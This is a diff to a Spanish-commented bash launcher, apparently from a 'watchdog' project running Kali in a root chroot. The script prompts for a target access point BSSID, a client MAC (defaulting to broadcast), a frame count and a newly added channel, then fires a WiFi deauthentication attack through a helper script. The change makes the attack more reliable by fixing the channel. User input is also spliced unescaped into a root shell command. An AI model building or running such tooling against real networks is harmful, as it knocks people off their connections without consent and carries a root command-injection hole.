@@ -7,7 +7,7 @@ PATHK="export PATH=/usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin:/sbin:/bin"
 PROJ="cd /root/watchdog-git"
 
 echo "== DEAUTH WIFI =="
-echo "Antena externa en modo monitor requerida (WD-MONITOR)."
+echo "El script pone la antena en monitor solo si hace falta."
 echo
 read -p "BSSID del AP objetivo (AA:BB:CC:DD:EE:FF): " BSSID
 if [ -z "$BSSID" ]; then echo "[X] Sin BSSID. Cancelado."; echo "[enter]"; read; exit 1; fi
@@ -15,8 +15,12 @@ read -p "Cliente (enter = broadcast FF:FF:FF:FF:FF:FF): " CLIENT
 [ -z "$CLIENT" ] && CLIENT="FF:FF:FF:FF:FF:FF"
 read -p "Cantidad de tramas [20]: " COUNT
 [ -z "$COUNT" ] && COUNT="20"
+# CANAL del AP: aireplay-ng NO salta de canal; sin esto la interfaz puede quedar
+# en otro canal y las tramas no llegan a nadie. Por la web app.py lo deduce del
+# ultimo scan, pero este atajo no tiene ese contexto: hay que ingresarlo a mano.
+read -p "Canal del AP (enter = canal actual de la antena): " CHANNEL
 
 echo
-echo "Lanzando deauth -> AP $BSSID | cliente $CLIENT | $COUNT tramas"
-su -c "chroot $KALI /bin/bash -c '$PATHK; $PROJ && bash scripts/kali-scripts/wifi_deauth.sh \"$BSSID\" \"$CLIENT\" \"$COUNT\"'"
+echo "Lanzando deauth -> AP $BSSID | cliente $CLIENT | $COUNT tramas | canal ${CHANNEL:-actual}"
+su -c "chroot $KALI /bin/bash -c '$PATHK; $PROJ && bash scripts/kali-scripts/wifi_deauth.sh \"$BSSID\" \"$CLIENT\" \"$COUNT\" \"$CHANNEL\"'"
 echo; echo "[enter para cerrar]"; read
